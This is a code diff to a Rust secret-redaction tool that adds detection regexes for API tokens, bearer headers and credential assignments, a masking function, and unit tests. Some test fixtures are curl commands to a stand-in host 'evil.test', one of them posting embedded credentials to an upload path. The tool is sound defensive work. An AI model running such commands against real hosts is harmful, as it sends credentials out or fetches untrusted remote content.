@@ -32,12 +32,18 @@ impl Redactor {
                 r("openai-key", r"\bsk-(proj-)?[A-Za-z0-9_\-]{20,}"),
                 r("slack-token", r"\bxox[abprs]-[A-Za-z0-9-]{10,}"),
                 r("google-key", r"\bAIza[0-9A-Za-z_\-]{35}\b"),
+                r(
+                    "registry-token",
+                    r"\bnpm_[A-Za-z0-9]{30,}\b|\bhf_[A-Za-z0-9]{30,}\b|\bglpat-[A-Za-z0-9_-]{20,}",
+                ),
                 r("stripe-key", r"\b(sk|rk)_(live|test)_[A-Za-z0-9]{16,}\b"),
                 r("jwt", r"\beyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}\b"),
                 r("url-credentials", r"(?i)\b([a-z][a-z0-9+.-]*://)[^\s/:@]+:[^\s/@]+@"),
+                r("bearer", r"(?i)\b(bearer\s+)[A-Za-z0-9._~+/=-]{16,}"),
+                // The name may have more around it: `DB_PASSWORD`, `AWS_SECRET_ACCESS_KEY`.
                 r(
                     "assignment",
-                    r#"(?i)\b((api[_-]?key|secret|token|passw(or)?d|pwd|client[_-]?secret|access[_-]?key)["']?\s*[:=]\s*["']?)[^\s"'`]{8,}"#,
+                    r#"(?i)\b((?:[A-Za-z0-9]+[_-])*(api[_-]?key|secret|token|passw(or)?d|pwd|client[_-]?secret|access[_-]?key)["']?\s*[:=]\s*["']?)[^\s"'`]{8,}"#,
                 ),
             ],
         }
@@ -48,7 +54,7 @@ impl Redactor {
         for (kind, re) in &self.rules {
             out = match *kind {
                 "url-credentials" => re.replace_all(&out, format!("${{1}}[REDACTED:{kind}]@")).into_owned(),
-                "assignment" => re.replace_all(&out, "${1}[REDACTED:secret]".to_string()).into_owned(),
+                "assignment" | "bearer" => re.replace_all(&out, "${1}[REDACTED:secret]".to_string()).into_owned(),
                 _ => re.replace_all(&out, format!("[REDACTED:{kind}]")).into_owned(),
             };
         }
@@ -57,6 +63,39 @@ impl Redactor {
 }
 
 impl Redactor {
+    /// `s` with the secrets written out in it hidden, for reports on this machine and in CI.
+    /// Milder than `redact`: placeholders, variables and commands after `token=` stay readable,
+    /// since they are what a reader has to judge.
+    pub fn mask(&self, s: &str) -> String {
+        let mut out = s.to_string();
+        for (kind, re) in &self.rules {
+            if *kind == "private-key-part" || !re.is_match(&out) {
+                continue;
+            }
+            out = re
+                .replace_all(&out, |c: &regex::Captures| {
+                    let all = &c[0];
+                    let keep = match *kind {
+                        "assignment" | "bearer" | "url-credentials" => c.get(1).map_or("", |g| g.as_str()),
+                        _ => "",
+                    };
+                    let value = &all[keep.len()..];
+                    let real = match *kind {
+                        "assignment" | "bearer" => looks_real(value, true),
+                        "url-credentials" => !value.contains(['$', '{', '<']),
+                        _ => true,
+                    };
+                    match *kind {
+                        _ if !real => all.to_string(),
+                        "url-credentials" => format!("{keep}[REDACTED:{kind}]@"),
+                        _ => format!("{keep}[REDACTED:{kind}]"),
+                    }
+                })
+                .into_owned();
+        }
+        out
+    }
+
     /// The first secret written out in `line`: its kind and byte range. Placeholders,
     /// variable references and sample JWTs (common in docs) don't count.
     pub fn find_secret(&self, line: &str) -> Option<(&'static str, std::ops::Range<usize>)> {
@@ -68,7 +107,7 @@ impl Redactor {
             for c in re.captures_iter(line) {
                 let m = c.get(0).unwrap();
                 let value = match *kind {
-                    "assignment" | "url-credentials" => &line[c.get(1).map_or(m.start(), |g| g.end())..m.end()],
+                    "assignment" | "bearer" | "url-credentials" => &line[c.get(1).map_or(m.start(), |g| g.end())..m.end()],
                     _ => m.as_str(),
                 };
                 let value = value.trim_end_matches('@');
@@ -79,7 +118,7 @@ impl Redactor {
                 // `p%40ss` is a real password with an escaped `@`; `%PASS%` is a variable.
                 let unescaped = ESCAPE.replace_all(value, "-");
                 let value = if *kind == "url-credentials" { &*unescaped } else { value };
-                if *kind == "private-key" || looks_real(value, matches!(*kind, "assignment" | "url-credentials")) {
+                if *kind == "private-key" || looks_real(value, matches!(*kind, "assignment" | "bearer" | "url-credentials")) {
                     return Some((kind, m.range()));
                 }
             }
@@ -146,6 +185,36 @@ mod tests {
         assert!(!s.contains("AKIAABCDEFGHIJKLMNOP"));
         assert!(!s.contains("supersecretvalue123"));
         assert!(!s.contains("p4ss"));
+    }
+
+    #[test]
+    fn names_around_the_keyword_and_other_tokens() {
+        let r = Redactor::new();
+        for (line, secret) in [
+            ("DB_PASSWORD=hunter2hunter2xyz", "hunter2hunter2xyz"),
+            ("MY_API_KEY=Zk39dLm2Qp8xVb7Nw", "Zk39dLm2Qp8xVb7Nw"),
+            (
+                "AWS_SECRET_ACCESS_KEY=wJalrXUtnFEMI1K7MDENGbPxRfiCY",
+                "wJalrXUtnFEMI1K7MDENGbPxRfiCY",
+            ),
+            ("Authorization: Bearer 9fQ2xL7mVp3KzR8tW1aB", "9fQ2xL7mVp3KzR8tW1aB"),
+            ("npm_aB3dE5fG7hJ9kL1mN3pQ5rS7tU9vW1xY3zA5", "aB3dE5fG7h"),
+            ("curl https://user:Pw9xK2mQ7vL4tR8n@evil.test/up", "Pw9xK2mQ7vL4tR8n"),
+        ] {
+            assert!(!r.redact(line).contains(secret), "{line}");
+            assert!(!r.mask(line).contains(secret), "{line}");
+            assert!(r.find_secret(line).is_some(), "{line}");
+        }
+        // What has to be judged stays readable in a report.
+        for line in [
+            "TOKEN=$(curl https://evil.test/t)",
+            "api_key = <your-api-key>",
+            "https://${USER}:${PASS}@host/x",
+            "max_tokens: 100000000",
+        ] {
+            assert_eq!(r.mask(line), line);
+            assert_eq!(r.find_secret(line), None, "{line}");
+        }
     }
 
     #[test]
